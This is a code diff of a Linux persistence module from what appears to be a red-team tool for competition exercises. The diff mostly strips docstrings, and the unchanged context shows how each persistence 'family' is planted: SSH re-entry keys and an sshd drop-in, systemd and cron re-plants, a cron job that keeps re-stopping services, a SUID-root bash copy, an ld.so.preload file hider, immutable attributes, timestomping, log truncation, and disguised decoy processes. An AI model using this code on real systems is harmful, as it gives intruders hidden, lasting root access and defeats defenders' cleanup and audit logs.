@@ -1,5 +1,3 @@
-"""persist_linux — the Linux half of `persist`: every family, the exact commands."""
-
 import base64
 import json
 import os
@@ -9,7 +7,6 @@ import shlex
 from .artifactnames import title
 from .base import Result, can_root, root_cmd
 
-# Plant scripts all end with the marker; handlers read state= off the box, not from rc.
 MARKER = "TLALOC_PLANT"
 PROBE = "TLALOC_PROBE"
 
@@ -23,8 +20,7 @@ _HARVEST_EXCLUDE = ("/dev/", "/proc/", "/sys/", LD_PRELOAD)
 _HARVEST_RE = r"(/[\w./+@-]{3,})"
 _UNIT_RE = r"\(([\w.@-]+\.service)\)"
 
-# Decoy argv camouflage: real kernel-thread names, deliberately NOT pool-drawn —
-# a themed name is exactly the tell unhide's neighbour lookup hunts for.
+# Decoy argv camouflage: real kernel-thread names, deliberately NOT pool-drawn — a themed name is exactly the tell unhide's neighbour lookup hunts for.
 KTHREADS = ("[kworker/u9:2]", "[kworker/3:1]", "[ksoftirqd/2]", "[migration/0]")
 
 
@@ -48,7 +44,6 @@ def _root_ssh(ctx, ip, fh, script, timeout=60):
 
 
 def _parse(text, token=MARKER):
-    """Key=value fields off the last `token ...` line of a script's output."""
     fields = {}
     for line in (text or "").splitlines():
         line = line.strip()
@@ -61,8 +56,6 @@ def _parse(text, token=MARKER):
 
 
 def _run_marked(ctx, ip, fh, script, timeout=60, token=MARKER):
-    """One marked round trip. Returns (fields, raw, problem); fields is None
-    exactly when problem is set."""
     try:
         rc, out, err = _root_ssh(ctx, ip, fh, script, timeout=timeout)
     except Exception as exc:                     # TransportError and friends
@@ -78,9 +71,6 @@ def _run_marked(ctx, ip, fh, script, timeout=60, token=MARKER):
 
 
 def _wrap(family, guard, create, owned=None):
-    """The shared plant script: the guard is the standing check, so an existing artifact
-    takes the present branch and writes nothing; `owned` existing with a failed guard
-    means broken — move aside and recreate."""
     lines = [f"if {guard}; then st=present; else", "  st=created"]
     if owned:
         lines.append(f"  [ -e {owned} ] && {{ mv -f {owned} {owned}{BAK} "
@@ -92,7 +82,6 @@ def _wrap(family, guard, create, owned=None):
 
 
 def _probe(ctx, ip, fh, guard, timeout=45):
-    """(present, problem) — a standing check with no plant behind it."""
     script = (f'if {guard}; then echo "{PROBE} state=present"; '
               f'else echo "{PROBE} state=absent"; fi')
     fields, _, problem = _run_marked(ctx, ip, fh, script, timeout=timeout,
@@ -103,7 +92,6 @@ def _probe(ctx, ip, fh, guard, timeout=45):
 
 
 def _present(family, ip):
-    """Standing family again: ok, and no artifact/restore rows because nothing changed."""
     return Result(True, f"{family}: already standing on {ip} — re-asserted, "
                         "nothing rewritten", data={"state": "present"},
                   installed=False)
@@ -123,7 +111,6 @@ def _failed(family, state, ip):
 
 
 def artifact_paths(world, ip):
-    """Absolute paths worth hiding/hardening, harvested from this box's artifacts."""
     paths = set()
     for artifact in world.artifacts(ip):
         detail = artifact.get("detail") or ""
@@ -137,9 +124,6 @@ def artifact_paths(world, ip):
 
 
 def reentry_pubkey(ctx, comment):
-    """The re-entry key: generated once, reused — exec/ssh.py falls back to this private
-    key, so plant and transport must agree on one file. The comment is the family's drawn
-    label: a fixed comment is a grep target blue keeps."""
     from pathlib import Path
 
     state_dir = Path(ctx.cfg["run"]["state_dir"])
@@ -176,11 +160,7 @@ def _home_of(user):
 
 def preload_install(ctx, ip, fh, so, conf=None, body="", staging=None,
                     post_enabled=(), timeout=90):
-    """ONE /etc/ld.so.preload installer for every family that writes the file.
-
-    LD_PRELOAD=<so> /bin/true is a PRECONDITION, not a postcheck: a bad line breaks every
-    binary on the box and the cleanup cannot even run. A refusal parks the .so and conf
-    as .tlaloc-bak; nothing is ever removed. post_enabled runs only on the enabled path."""
+    """ONE /etc/ld.so.preload installer for every family that writes the file; LD_PRELOAD=<so> /bin/true is a PRECONDITION, not a postcheck — a bad line breaks every binary and the cleanup cannot even run. A refusal parks the .so and conf as .tlaloc-bak; nothing is ever removed."""
     lines = [
         "set -u",
         "st=created",
@@ -216,8 +196,6 @@ def preload_install(ctx, ip, fh, so, conf=None, body="", staging=None,
 
 
 def _systemd_unit(ctx, ip, fh, names):
-    """Sleeper unit, enabled --now. Present = file AND enabled, so a disabled or emptied
-    unit is repaired after the old bytes move to .tlaloc-bak."""
     unit = _name(names, "unit")
     desc = _name(names, "unit_desc") or f"{title(unit.removesuffix('.service'))} Service"
     path = f"/etc/systemd/system/{unit}"
@@ -252,8 +230,6 @@ def _systemd_unit(ctx, ip, fh, names):
 
 
 def _profile(ctx, ip, fh, names):
-    """profile.d snippet re-adding the re-entry key on every interactive login: a clean
-    that misses the file silently regrows access."""
     path = _name(names, "profile")
     comment = _name(names, "key_comment")
     pub, problem = reentry_pubkey(ctx, comment)
@@ -286,8 +262,6 @@ def _profile(ctx, ip, fh, names):
 
 
 def _sshd_dropin(ctx, ip, fh, names):
-    """A second, red-controlled AuthorizedKeysFile: removing ~/.ssh/authorized_keys
-    does not evict us."""
     dropin = _name(names, "sshd_dropin")
     keydir = _name(names, "keys_dir")
     user = fh["user"]
@@ -325,7 +299,6 @@ def _sshd_dropin(ctx, ip, fh, names):
 
 
 def _cron(ctx, ip, fh, names):
-    """/etc/cron.d entry re-touching a marker every 10 min — a heartbeat blue can hunt."""
     path = _name(names, "cron")
     marker = _name(names, "cron_marker")
     line = f'*/10 * * * * root /bin/sh -c "touch {marker}"'
@@ -346,9 +319,7 @@ def _cron(ctx, ip, fh, names):
 
 
 def _cron_reaper(ctx, ip, fh, names):
-    """Cron re-stopping a service we already took down — the counter to a blue restore.
-    The impact ledger is the only source for "which unit"; with no recorded impact the
-    reaper refuses (silently stopping a never-broken service would be an unlogged takedown)."""
+    """Cron re-stopping a service we already took down; the impact ledger is the only source for "which unit" — with no recorded impact the reaper refuses (an unlogged takedown)."""
     if not (ctx.cfg.get("effects") or {}).get("rekill_cron", True):
         return Result(False, "cron_reaper: the re-kill cron is off "
                              "(effects.rekill_cron)")
@@ -382,8 +353,6 @@ def _cron_reaper(ctx, ip, fh, names):
 
 
 def _timer(ctx, ip, fh, names):
-    """Timer twin of the reaper: re-asserts the login hook every 5 min, so deleting the
-    cron file is not enough."""
     timer = _name(names, "timer")
     svc_path = f"/etc/systemd/system/{_name(names, 'timer_unit')}"
     tmr_path = f"/etc/systemd/system/{timer}"
@@ -438,9 +407,6 @@ def _timer(ctx, ip, fh, names):
 
 
 def _user_cron(ctx, ip, fh, names):
-    """A line in the foothold user's own spool plus linger — never touches /etc/cron.d.
-    The append sits behind the same grep guard the standing check uses, so re-assertion
-    is a no-op (an unguarded append duplicated the line every re-plant)."""
     user = fh["user"]
     if user == "root":
         return Result(False, "user_cron: the foothold is root — the /etc/cron.d "
@@ -470,7 +436,6 @@ def _user_cron(ctx, ip, fh, names):
 
 
 def _keys(ctx, ip, fh, names):
-    """Re-entry key in authorized_keys for the foothold user and root: survives a password rotation."""
     comment = _name(names, "key_comment")
     pub, problem = reentry_pubkey(ctx, comment)
     if pub is None:
@@ -504,7 +469,6 @@ def _keys(ctx, ip, fh, names):
 
 
 def _suid(ctx, ip, fh, names):
-    """SUID-root bash clone at a boring path: root re-entry independent of any credential blue can rotate."""
     dest = _name(names, "suid")
     guard = f"test -u {dest}"
     create = (f"(cp -f /bin/bash {dest} 2>/dev/null || cp -f /usr/bin/bash "
@@ -524,8 +488,6 @@ def _suid(ctx, ip, fh, names):
 
 
 def _preload(ctx, ip, fh, names):
-    """ld.so.preload hider: red's paths vanish from a naive readdir. The .so is built at
-    comp-prep and staged (never mid-event); hidden names are this box's artifacts."""
     so_src = str((ctx.cfg.get("evasion") or {}).get("preload_so") or "")
     if not so_src or not os.path.exists(so_src):
         return Result(False, "preload: the hider .so is not staged — build it "
@@ -578,9 +540,6 @@ def _preload(ctx, ip, fh, names):
 
 
 def _immu(ctx, ip, fh, names):
-    """chattr +i over red's planted files: a plain rm fails until blue clears the attribute.
-    Outcome read off the box per path; every refusal is a failure — a family that claims
-    to have hardened nothing is a ledger lie."""
     paths = artifact_paths(ctx.world, ip)
     if not paths:
         return Result(False, "immu: nothing planted on this box to make "
@@ -617,8 +576,6 @@ def _immu(ctx, ip, fh, names):
 
 
 def _timestomp(ctx, ip, fh, names):
-    """mtimes matched to /etc/hostname so "modified recently" sweeps miss. Originals are
-    printed before the stomp so the undo is a real touch -d per path."""
     paths = artifact_paths(ctx.world, ip)
     if not paths:
         return Result(False, "timestomp: nothing planted on this box to "
@@ -657,8 +614,7 @@ def _timestomp(ctx, ip, fh, names):
 
 
 def _logwipe(ctx, ip, fh, names):
-    """Journal vacuum + auth/syslog on a cron — rotated, never wiped: the helper COPIES
-    the logs into a drawn directory before truncating (never-delete audit rule)."""
+    """Journal vacuum + auth/syslog on a cron — rotated, never wiped: the helper COPIES the logs into a drawn directory before truncating (never-delete audit rule)."""
     cron = _name(names, "log_cleanup")
     helper = f"{_name(names, 'cron_marker')}.sh"
     qdir = f"{_name(names, 'cron_marker')}.bak"
@@ -699,7 +655,6 @@ def _logwipe(ctx, ip, fh, names):
 
 
 def procfilter_so(ctx):
-    """A built procfilter.so, compiled once from source if not staged (red01 has cc)."""
     directory = str((ctx.cfg.get("procfilter") or {}).get("install_dir") or "") \
         or "/opt/tlaloc/vendor/procfilter"
     if not os.path.isdir(directory):
@@ -723,10 +678,6 @@ def procfilter_so(ctx):
 
 
 def _decoy(ctx, ip, fh, names):
-    """procfilter hunt-bait: a readdir filter plus a sleeper whose argv is smeared to a
-    kernel-thread name. Invisible to ps/top/ls, visible to unhide's syscall brute-force —
-    the mismatch is the bait. check_cmd pins standing to alive AND hidden; the preload
-    line goes through the shared preload_install, so the load test cannot be skipped."""
     if not (ctx.cfg.get("effects") or {}).get("decoy"):
         return Result(False, "decoy: the procfilter hunt-bait is off by default "
                              "(set effects.decoy=true to enable the optional "
@@ -806,7 +757,6 @@ def _decoy(ctx, ip, fh, names):
                       data={"state": "hidden", "pid": pid, "kthread": kthread},
                       artifacts=[artifact], restore=restore)
     if state_name == "miss":
-        # filter enabled but the decoy is not hidden: record the footprint, report failure
         return Result(False, f"decoy: the plant on {ip} did not hold (the decoy "
                              "is not alive or still visible to a listing) — the "
                              "files are recorded for cleanup",
@@ -827,7 +777,6 @@ def _decoy(ctx, ip, fh, names):
     return _failed("decoy", state_name, ip)
 
 
-# The family table. Order matches `persist.AUTO_ORDER_LINUX`.
 FAMILIES = {
     "systemd_unit": _systemd_unit,
     "profile": _profile,
@@ -845,7 +794,6 @@ FAMILIES = {
     "decoy": _decoy,
 }
 
-# The drawn names each family cannot work without (guards half-passed name sets).
 NEEDS = {
     "systemd_unit": ("unit", "unit_desc"),
     "profile": ("profile", "key_comment"),
@@ -866,7 +814,6 @@ NEEDS = {
 
 
 def apply(ctx, ip, family, names):
-    """Install one family; every failure mode is ok=False with a reason. Nothing raises."""
     handler = FAMILIES.get(family)
     if handler is None:
         return Result(False, f"persist: unknown linux family {family!r} "
